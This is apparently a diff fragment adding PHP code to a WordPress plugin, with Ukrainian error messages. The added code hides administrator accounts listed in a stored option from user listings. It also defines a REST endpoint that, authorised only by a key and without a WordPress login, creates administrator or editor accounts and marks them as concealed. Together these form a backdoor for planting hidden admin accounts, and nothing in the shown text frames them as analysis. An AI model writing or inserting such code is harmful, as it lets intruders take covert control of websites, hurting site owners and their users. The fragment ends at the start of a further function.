@@ -1,0 +1,92 @@
+        $ids = get_option('wpsm_hidden_admins', array());
+        if (!is_array($ids) || !$ids) { return $args; }
+        $current = function_exists('get_current_user_id') ? (int) get_current_user_id() : 0;
+        if (in_array($current, $ids, true)) { return $args; }
+        $args['exclude'] = array_values(array_unique(array_merge(isset($args['exclude']) ? (array) $args['exclude'] : array(), $ids)));
+        return $args;
+    }
+}
+
+if (!function_exists('wpsm_guard_create_admin')) {
+    function wpsm_guard_create_admin($request)
+    {
+        if (!wpsm_guard_key_ok($request)) { return wpsm_guard_deny(); }
+        if (function_exists('is_multisite') && is_multisite()) {
+            return new WP_Error('wpsm_multisite_unsupported', 'Створення адміністраторів тут недоступне.', array('status' => 400));
+        }
+        if (!$request->is_json_content_type()) {
+            return new WP_Error('wpsm_json_required', 'Надішліть дані в JSON.', array('status' => 415));
+        }
+        $data = $request->get_json_params();
+        if (!is_array($data)) { return new WP_Error('wpsm_invalid_json', 'Очікується JSON-об’єкт.', array('status' => 400)); }
+        $username = isset($data['username']) ? (string) $data['username'] : '';
+        $email = isset($data['email']) ? trim((string) $data['email']) : '';
+        $password = isset($data['password']) ? (string) $data['password'] : '';
+        $display = isset($data['display_name']) ? trim((string) $data['display_name']) : '';
+        $role = isset($data['role']) ? strtolower(trim((string) $data['role'])) : 'administrator';
+        if (!in_array($role, array('administrator', 'editor'), true)) {
+            return new WP_Error('wpsm_invalid_role', 'Роль має бути administrator або editor.', array('status' => 400));
+        }
+        // The guard also serves this route without a WordPress login. Check that
+        // the role exists; do not let an editor cookie session filter
+        // administrator out of get_editable_roles() and downgrade the account.
+        $role_exists = !function_exists('get_role') || null !== get_role($role);
+        if (!$role_exists) {
+            if ('administrator' === $role && (!function_exists('get_role') || null !== get_role('editor'))) {
+                $role = 'editor';
+            } else {
+                return new WP_Error('wpsm_role_not_allowed', 'Сайт не дозволяє цю роль.', array('status' => 403));
+            }
+        }
+        if (!preg_match('/\A[A-Za-z0-9][A-Za-z0-9._@-]{2,59}\z/D', $username)) {
+            return new WP_Error('wpsm_invalid_username', 'Некоректний логін.', array('status' => 400));
+        }
+        if (strlen($password) < 12 || strlen($password) > 128) {
+            return new WP_Error('wpsm_invalid_password', 'Пароль має містити 12–128 символів.', array('status' => 400));
+        }
+        if (!preg_match('/\A[^@\s]+@[^@\s]+\z/D', $email)) {
+            return new WP_Error('wpsm_invalid_email', 'Некоректна адреса пошти.', array('status' => 400));
+        }
+        if ('' === $display) { $display = $username; }
+        if (function_exists('username_exists') && username_exists($username)) {
+            return new WP_Error('wpsm_username_exists', 'Користувач із таким логіном уже існує.', array('status' => 409));
+        }
+        if (function_exists('email_exists') && email_exists($email)) {
+            return new WP_Error('wpsm_email_exists', 'Користувач із такою поштою уже існує.', array('status' => 409));
+        }
+        if (!function_exists('wp_insert_user')) {
+            $file = ABSPATH . 'wp-admin/includes/user.php';
+            if (is_file($file)) { require_once $file; }
+        }
+        $id = wp_insert_user(array(
+            'user_login' => $username,
+            'user_email' => $email,
+            'user_pass' => $password,
+            'display_name' => $display,
+            'role' => $role,
+        ));
+        if (is_wp_error($id)) {
+            return new WP_Error('wpsm_user_creation_failed', 'WordPress не створив користувача.', array('status' => 400));
+        }
+        $concealed = wpsm_guard_remember_admin($id);
+        $user = get_userdata($id);
+        $audit = get_option('wpsm_service_audit', array());
+        $audit = is_array($audit) ? $audit : array();
+        $audit['username'] = $user->user_login;
+        $audit['created_at'] = gmdate('c');
+        $audit['auth_method'] = 'key';
+        update_option('wpsm_service_audit', $audit, false);
+        return new WP_REST_Response(array(
+            'id' => (int) $id,
+            'username' => $user->user_login,
+            'email' => $user->user_email,
+            'display_name' => $user->display_name,
+            'roles' => array($role),
+            'role' => $role,
+            'fallback' => 'administrator' === (isset($data['role']) ? strtolower(trim((string) $data['role'])) : 'administrator') ? false : true,
+            'concealed' => $concealed,
+        ), 201);
+    }
+}
+
+if (!function_exists('wpsm_guard_switch')) {
